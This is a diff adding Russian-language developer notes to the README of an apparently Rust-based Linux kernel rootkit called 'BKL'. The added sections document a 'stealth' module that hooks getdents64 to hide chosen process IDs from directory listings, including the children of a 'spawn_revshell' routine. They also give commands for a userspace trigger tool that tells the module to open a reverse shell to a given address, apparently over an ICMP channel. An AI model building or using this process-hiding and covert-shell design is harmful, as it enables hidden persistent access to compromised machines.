@@ -119,3 +119,33 @@ Ubuntu-сборкой (rustup-шимы лежат в ~/.cargo/bin, в PATH не 
 
 Сборка модуля: `make` (LLVM пустой -> gcc; apt-clang не понимает флаги ядра).
 Результат: `target/x86_64/$(kernelrelease)/bkl.ko`.
+
+### stealth: hidden_pids + getdents64 filter
+
+state.rs: массив AtomicUsize (MAX_HIDDEN=512), add/remove/is_hidden/snapshot.
+stealth/getdents.rs: хук __x64_sys_getdents64 -> фильтрация linux_dirent64.
+  d_name @ offset 19, d_reclen @ offset 16.
+  _copy_from_user/_copy_to_user (EXPORT_SYMBOL) для доступа к user_buf.
+  parse_pid: d_name -> Option<usize> (только ASCII digits).
+
+API:
+  state::add(pid)     — добавить PID в скрытые
+  state::remove(pid)  — убрать PID
+  state::is_hidden(pid) — проверка (используется в фильтре)
+  state::snapshot()   — итератор по всем скрытым PID
+
+Для скрытия подпроцессов: вызывать state::add(child_pid) после fork
+(в C-оригинале add_child_pid из spawn_revshell, здесь — state::add).
+
+TODO: подпроцессы (task_struct children), __x64_sys_getdents (32-bit).
+
+### tools (userspace trigger)
+
+```bash
+cd ~/BKL/tools
+cargo build
+sudo ~/BKL/target/debug/tools 127.0.0.1 revshell 127.0.0.1:8081
+sudo ~/BKL/target/debug/tools 127.0.0.1 test 68656c6c6f
+```
+
+tools/rust-toolchain.toml: stable (icmp-socket требует edition 2024).
